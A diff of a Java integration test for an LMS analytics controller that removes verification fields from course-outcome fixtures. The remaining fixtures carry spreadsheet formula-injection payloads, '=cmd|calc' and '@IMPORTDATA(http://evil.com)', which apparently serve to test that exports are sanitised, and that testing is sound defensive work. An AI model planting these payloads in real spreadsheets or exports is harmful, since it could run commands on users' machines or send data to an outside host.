@@ -23,7 +23,6 @@ import com.hcmute.lms.lmsapi.document.StudentResult;
 import com.hcmute.lms.lmsapi.document.Syllabus;
 import com.hcmute.lms.lmsapi.document.Term;
 import com.hcmute.lms.lmsapi.document.User;
-import com.hcmute.lms.lmsapi.document.Verification;
 import com.hcmute.lms.lmsapi.enums.AggregateScopeType;
 import com.hcmute.lms.lmsapi.enums.CalculationScope;
 import com.hcmute.lms.lmsapi.enums.CalculationStatus;
@@ -34,7 +33,6 @@ import com.hcmute.lms.lmsapi.enums.ResultStatus;
 import com.hcmute.lms.lmsapi.enums.Role;
 import com.hcmute.lms.lmsapi.enums.SectionStatus;
 import com.hcmute.lms.lmsapi.enums.SyllabusStatus;
-import com.hcmute.lms.lmsapi.enums.VerificationStatus;
 import com.hcmute.lms.lmsapi.testsupport.IntegrationTestBase;
 import java.io.ByteArrayInputStream;
 import java.time.Instant;
@@ -513,8 +511,6 @@ class AnalyticsControllerIntegrationTest extends IntegrationTestBase {
                     .contentOriginal("=cmd|calc")
                     .bloomLevel(1)
                     .measurement(CloMeasurement.builder().defaultPassThreshold(0.5).build())
-                    .verification(
-                        Verification.builder().status(VerificationStatus.UNVERIFIED).build())
                     .build());
     Clo formulaClo2 =
         mongo()
@@ -526,8 +522,6 @@ class AnalyticsControllerIntegrationTest extends IntegrationTestBase {
                     .contentOriginal("@IMPORTDATA(http://evil.com)")
                     .bloomLevel(1)
                     .measurement(CloMeasurement.builder().defaultPassThreshold(0.5).build())
-                    .verification(
-                        Verification.builder().status(VerificationStatus.UNVERIFIED).build())
                     .build());
 
     try {
@@ -724,8 +718,6 @@ class AnalyticsControllerIntegrationTest extends IntegrationTestBase {
                     .contentOriginal("=cmd|calc")
                     .bloomLevel(1)
                     .measurement(CloMeasurement.builder().defaultPassThreshold(0.5).build())
-                    .verification(
-                        Verification.builder().status(VerificationStatus.UNVERIFIED).build())
                     .build());
     try {
       MvcResult res =
